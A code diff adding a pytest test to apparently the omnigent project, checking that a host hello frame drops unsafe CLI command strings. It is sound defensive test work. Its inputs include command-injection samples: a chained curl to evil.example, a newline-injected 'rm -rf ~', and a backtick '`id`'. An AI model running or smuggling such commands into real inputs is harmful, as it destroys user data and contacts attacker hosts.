@@ -905,6 +905,35 @@ def test_hello_frame_without_interactive_shells_is_backward_compatible() -> None
     assert decoded.cli_command is None
 
 
+@pytest.mark.parametrize(
+    "cli_command",
+    [
+        "acme omni; curl evil.example",
+        "acme omni\nrm -rf ~",
+        "acme  omni",
+        "acme `id`",
+        "",
+        "a" * 129,
+    ],
+)
+def test_hello_frame_drops_unusable_cli_command(cli_command: str) -> None:
+    """A CLI command that is not plain words is dropped, keeping the hello."""
+    decoded = decode_host_frame(
+        json.dumps(
+            {
+                "kind": "host.hello",
+                "version": "0.1.0",
+                "frame_protocol_version": 1,
+                "name": "wrapped-host",
+                "cli_command": cli_command,
+            }
+        )
+    )
+    assert isinstance(decoded, HostHelloFrame)
+    assert decoded.name == "wrapped-host"
+    assert decoded.cli_command is None
+
+
 def test_hello_frame_capabilities_round_trip() -> None:
     """Advertised capability tokens survive encode → decode."""
     from omnigent.host.frames import CAP_CODEX_SIDE_CHAT
